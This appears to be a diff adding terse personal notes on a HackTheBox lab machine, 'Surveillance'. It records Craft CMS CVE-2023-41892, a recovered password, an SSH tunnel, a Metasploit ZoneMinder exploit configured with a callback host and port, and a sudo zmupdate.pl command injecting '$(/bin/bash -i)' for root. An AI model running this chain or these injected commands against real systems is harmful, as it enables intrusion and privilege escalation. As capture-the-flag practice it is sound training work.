@@ -1,0 +1,15 @@
+http://surveillance.htb/
+http://surveillance.htb/admin/login
+craftcms 4.4.14
+CVE-2023-41892
+file: .../backup/xx.zip
+pwd: starcraft122490
+user: matthew
+Service: zonenminder:8080
+$ ssh -L 4444:127.0.0.1:8080 metthew@surviellance.htb
+msf: expl(unix/webapp/zoneminder_snapshots)
+expl()> set rhost 127.0.0.1, RPORT 4444, LHOST 10.10.14.138, LPORT 4554, targeturi /
+expl()> run
+§ shell
+§ python3 -c 'import pty;pty.spawn("/bin/bash")'
+$ sudo /usr/bin/zmupdate.pl --version=1 --user='$(/bin/bash -i)' --pass=ZoneMinderPassword2023
